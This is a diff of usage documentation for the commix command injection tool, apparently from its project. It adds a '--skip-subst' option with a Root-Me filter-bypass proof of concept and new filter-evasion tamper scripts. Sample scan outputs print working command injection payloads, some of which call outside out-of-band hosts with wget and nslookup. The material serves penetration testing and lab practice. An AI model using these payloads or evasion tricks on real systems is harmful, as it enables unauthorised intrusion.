-  * Technique: File-based
-  * Challenge: The target must work out 9323913 + 2603242 and answer whether it is 11927155, drawn at random after the scan started.
+ * Control: unmodified request: 0.017s on average over 30 samples.
+ * Verdict: The target worked out the value and answered it through the delay. (PROVEN)
+ * Parameter: addr (GET)
+ * Technique: File-based
+ * Challenge: The target must work out 9323913 + 2603242 and answer whether it is 11927155, drawn at random after the scan started.
                (the delay is the answer: held back where the product matches, returned at once where it does not.)
                matches: 3.04s
                does not: 0.06s
                (one request each, timed the way every other request in the run is.)
                spent: 2 requests, 3.11s
-  * Control: unmodified request: 0.017s on average over 30 samples.
-  * Verdict: The target worked out the value and answered it through the delay. (PROVEN)
+ * Control: unmodified request: 0.017s on average over 30 samples.
+ * Verdict: The target worked out the value and answered it through the delay. (PROVEN)
 ```
 
 > [!NOTE]
@@ -3418,9 +3511,9 @@ python commix.py --url="http://commix-testbed/scenarios/stateful/oob.php?addr=12
 [info] GET parameter 'addr' appears to be injectable via out-of-band (HTTPS) blind command injection technique.
 Identified the following injection point with a total of 12 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Out-of-band (HTTPS)
-  * Type: Blind command injection
-  * Payload: GQS;wget -qO- https://72a0aal1zqvb09mbbob0xc0yiu2p9ufiu.oast.fun/RFEDZI$((7577+9175))RFEDZI;
+ * Technique: Out-of-band (HTTPS)
+ * Type: Blind command injection
+ * Payload: GQS;wget -qO- https://72a0aal1zqvb09mbbob0xc0yiu2p9ufiu.oast.fun/RFEDZI$((7577+9175))RFEDZI;
 ```
 
 ### Self-hosted out-of-band server
@@ -3460,9 +3553,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 [info] GET parameter 'addr' appears to be injectable via out-of-band (DNS) blind command injection technique.
 Identified the following injection point with a total of 10 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Out-of-band (DNS)
-  * Type: Blind command injection
-  * Payload: NBF;nslookup 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;getent hosts 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;host 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;ping -c1 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;
+ * Technique: Out-of-band (DNS)
+ * Type: Blind command injection
+ * Payload: NBF;nslookup 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;getent hosts 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;host 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;ping -c1 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;
 ```
 
 ### Out-of-band scheme
@@ -3482,9 +3575,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 [info] GET parameter 'addr' appears to be injectable via out-of-band (HTTP) blind command injection technique.
 Identified the following injection point with a total of 12 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Out-of-band (HTTP)
-  * Type: Blind command injection
-  * Payload: KSC;wget -qO- http://lbx2zcnplgaulz70gn2n00kgc4pbox5do.oast.fun/LOSMHW$((8507+9551))LOSMHW;
+ * Technique: Out-of-band (HTTP)
+ * Type: Blind command injection
+ * Payload: KSC;wget -qO- http://lbx2zcnplgaulz70gn2n00kgc4pbox5do.oast.fun/LOSMHW$((8507+9551))LOSMHW;
 ```
 
 ### Out-of-band polling interval
@@ -3618,7 +3711,7 @@ It applies to the heuristic test, the results-based payloads, the code evaluatio
 
 > [!NOTE]
 > - This is a payload-shape option, not a speed one. The number of requests is unchanged.
-> - It cannot help where arithmetic is the technique itself rather than the proof: the time-based and tempfile-based payloads gate their delay on `sleep $((...))`, so a target that rejects arithmetic expansion outright is beyond the reach of those techniques whatever this switch is set to.
+> - It cannot help where arithmetic is the technique itself rather than the proof: the time-based and tempfile-based payloads gate their delay on `sleep $((...))`, so a target that rejects arithmetic expansion outright is beyond the reach of those techniques whatever this switch is set to. [`--skip-subst`](#confirm-the-time-based-technique-with-a-plain-uncomputed-delay) is the switch for that case.
 > - `--tamper=backticks` is worth trying alongside it, since it moves command substitution from `$(...)` to backticks.
 
 ```bash 
@@ -3632,21 +3725,65 @@ shape at all, so `--skip-calc` changes nothing for them:
 ```text
 Identified the following injection point with a total of 78 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: OUX;echo KJEBPF$(echo KJEBPF)KJEBPF;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: OUX;echo KJEBPF$(echo KJEBPF)KJEBPF;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: OUX;UUP="$(echo FCVIEA)";if [ ${#UUP} -eq 6 ];then echo HGBNFJ;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: OUX;UUP="$(echo FCVIEA)";if [ ${#UUP} -eq 6 ];then echo HGBNFJ;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: OUX;UUP=$(echo NKJHZU);UUP1=${#UUP};sleep $((5*(6==$UUP1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: OUX;UUP=$(echo NKJHZU);UUP1=${#UUP};sleep $((5*(6==$UUP1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: OUX;UUP=$(echo TJNWQH >/tmp/MMOFCF.txt);UUP1=$(cat /tmp/MMOFCF.txt);if [ 6 -eq ${#UUP1} ];then echo HGBNFJ;fi;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: OUX;UUP=$(echo TJNWQH >/tmp/MMOFCF.txt);UUP1=$(cat /tmp/MMOFCF.txt);if [ 6 -eq ${#UUP1} ];then echo HGBNFJ;fi;
+```
+
+### Confirm the time-based technique with a plain, uncomputed delay
+Switch: `--skip-subst`
+
+Every technique's proof of execution nests a command substitution somewhere - results-based to tell
+real execution from mere reflection, time-based to compute the delay it gates on, out-of-band to
+compute the value it checks for in the interaction. A filter blocking both `$(...)` and a backtick at
+once (not just arithmetic, the whole mechanism) defeats all of them, and no tamper script can route
+around it: a tamper rewrites syntax, it does not invent a third command-substitution form POSIX shell
+does not have.
+
+`--skip-subst` gives the time-based technique a plain `sleep N` instead, with nothing computed at
+all, and turns its false-positive check into an `if test COND` / `then sleep N` / `fi` block -
+branching on a real exit status with nothing but the `test` builtin and a newline, where `[ COND ]`
+followed by reading `$?` would need a `]` and a `$` that the same filter is just as likely to block.
+
+> [!NOTE]
+> - This proves the parameter is vulnerable; it does not read a command's output back. `--os-cmd`
+>   under this switch fires the command for real - a `sleep` confirms the shell reached it - but
+>   cannot retrieve what it printed, since that still needs `$(...)` for the character-by-character
+>   comparison the retrieval is built on.
+> - Only the separators that run what follows them unconditionally (`;`, a newline, `&`) get the
+>   plain delay; `&&`, `||` and `|` still use the computed check, since a plain `sleep` after them is
+>   not guaranteed to run at all.
+> - Combine with `--technique=t`, since results-based, boolean-based, file-based and out-of-band all
+>   still depend on a working command substitution and fail cleanly under this kind of filter.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ctf/rootme_filter_bypass.php" --data="ip=127.0.0.1" --technique=t --skip-subst
+```
+
+**PoC (verified against `http://localhost:8081`, recreating [Root-Me: Command injection - Filter
+bypass](https://www.root-me.org/en/Challenges/Web-Server/Command-injection-Filter-bypass), whose
+`preg_replace()` blacklist strips `\ $ | `` ; & < > ]` outright):**
+```text
+Identified the following injection point with a total of 85 HTTP(S) requests:
+Parameter: ip (POST)
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1\nsleep 5
+[09:58:55] [info] Fetching the target environment.
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell: 'POSIX'
 ```
 
 ### Skip parameters with empty values during injection tests
@@ -3732,21 +3869,21 @@ three tries, so the file-based point is confirmed rather than abandoned:
 Unable to write to '/var/www/html/'. Do you want to use '/tmp/' instead? [Y/n] Y
 Identified the following injection point with a total of 70 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: KNN;echo PGQCAT$((32+56))$(echo PGQCAT)PGQCAT;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: KNN;echo PGQCAT$((32+56))$(echo PGQCAT)PGQCAT;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: KNN;HFU="$(echo CXBMKG)";if [ ${#HFU} -eq 6 ];then echo LSZDZM;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: KNN;HFU="$(echo CXBMKG)";if [ ${#HFU} -eq 6 ];then echo LSZDZM;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: KNN;HFU=$(echo BVKVQP);HFU1=${#HFU};sleep $((5*(6==$HFU1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: KNN;HFU=$(echo BVKVQP);HFU1=${#HFU};sleep $((5*(6==$HFU1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: KNN;HFU=$(echo MWUPND >/tmp/HRITHR.txt);HFU1=$(cat /tmp/HRITHR.txt);if [ 6 -eq ${#HFU1} ];then echo LSZDZM;fi;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: KNN;HFU=$(echo MWUPND >/tmp/HRITHR.txt);HFU1=$(cat /tmp/HRITHR.txt);if [ 6 -eq ${#HFU1} ];then echo LSZDZM;fi;
 ```
 
 ### Run thorough tests only on positive heuristics
@@ -3762,9 +3899,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 Resumed the following injection point(s) from stored session:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: WWJ;echo TCZNCP$((38+20))$(echo TCZNCP)TCZNCP;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: WWJ;echo TCZNCP$((38+20))$(echo TCZNCP)TCZNCP;
 ```
 
 ---
@@ -3794,12 +3931,15 @@ column below records those restrictions.
 | Script | Applies to | Description |
 |---|---|---|
 | `ansiquote` | ANSI-C quoting, not eval | Rewrites the command names and paths in a given payload as ANSI-C quoted hex ($'\x63\x61\x74'). |
+| `ansiquoteoctal` | ANSI-C quoting, not eval | Rewrites the command names and paths in a given payload as ANSI-C quoted octal ($'\143\141\164'), for a filter blocking every letter (including the 'x' `ansiquote`'s hex escapes need). |
 | `backslashes` | POSIX shell, not eval | Adds back slashes (\) between the characters in a given payload. |
 | `backticks` | POSIX shell, not `--interpreter` | Uses backticks (&#96;) instead of "$()" for command substitution in a given payload. |
 | `caret` | **Windows** | Adds caret symbol (^) between the characters in a given payload. |
 | `cmd2loop` | POSIX shell, not eval | Wraps the payload's command in a single-iteration "for" loop, so it is reached through a shell keyword instead of a separator. |
+| `cmd2redir` | POSIX shell | Rewrites a user-supplied "command path" as "command<>path", folding the one space between them into a redirection operator instead, for a target that lets no whitespace through at all. |
 | `cmd2var` | POSIX shell | Splits the name of the user-supplied operating system command across unset shell variables. |
 | `cmd2wildcard` | POSIX shell | Replaces the paths in the user-supplied operating system command with wildcards (/[b]in/[c]at). |
+| `dashlesstest` | POSIX shell, not eval | Runs `test`'s numeric comparisons without a "-" of their own - equality as string comparison, ordering through `expr`, whichever side of the comparison holds the plain number - for a target that strips a bare "-" outright. |
 | `dollaratsigns` | POSIX shell, not eval | Adds dollar sign followed by an at-sign ($@) between the characters in a given payload. |
 | `dollarstars` | POSIX shell, not eval | Adds dollar sign followed by an asterisk ($*) between the characters in a given payload. |
 | `doublequotes` | not eval | Adds double quotes (") between the characters in a given payload. |
@@ -3807,6 +3947,7 @@ column below records those restrictions.
 | `nested` | POSIX shell, not eval | Adds double quotes (") around a given payload. |
 | `phpconcat` | PHP code injection only | Runs the command through a PHP function named in concatenated pieces ('she'.'ll_e'.'xec'). |
 | `phphexname` | PHP code injection only | Runs the command through a PHP function named in hex ("\x73\x68\x65\x6c\x6c\x5f\x65\x78\x65\x63"). |
+| `phpnoletters` | PHP code injection only | Runs the payload with no ASCII letter in it, reaching PHP's own execution functions through a name built from octal escapes ("\143\141\154\154..."), for a filter that rejects any letter outright. |
 | `phpserverheaders` | PHP code injection only, not time-related | Moves the function and the command out of the payload and into HTTP headers it reads back through `$_SERVER`. |
 | `printf2echo` | POSIX shell, not eval | Replaces the printf-based ASCII to Decimal `printf "%d" "'$char'"` with `echo -n $char | od -An -tuC | xargs`. |
 | `pyhexname` | Python code injection only | Runs the command through a Python module and function named in hex ("\x6f\x73", "\x70\x6f\x70\x65\x6e"). |
@@ -3820,8 +3961,10 @@ column below records those restrictions.
 | `space2brace` | brace expansion | Replaces the space character (%20) with a brace expansion ({a,b}) in a given payload. |
 | `space2htab` | any | Replaces space character (%20) with horizontal tab (%09) in a given payload. |
 | `space2ifs` | POSIX shell | Replaces space character (%20) with the internal field separator ($IFS) in a given payload. |
+| `space2ifsraw` | POSIX shell | Replaces space character (%20) with '$IFS$9' (no braces, no quotes) in a given payload, for a filter that blocks both at once. |
 | `space2plus` | any | Replaces space character (%20) with plus (+) in a given payload. |
 | `space2vtab` | **Windows** | Replaces space character (%20) with vertical tab (%0b) in a given payload. |
+| `unicodequote` | POSIX shell, not eval | Replaces single quotes (') with the fullwidth apostrophe (U+FF07, ＇) in a given payload, for a filter that strips a literal quote before a later Unicode normalization step folds it back into one. |
 | `uninitializedvariable` | POSIX shell, not eval | Adds (randomly generated) uninitialized bash variables between the characters of each command in a given payload. |
 | `xforwardedfor` | any | Appends a fake HTTP header 'X-Forwarded-For' (and similar). |
 
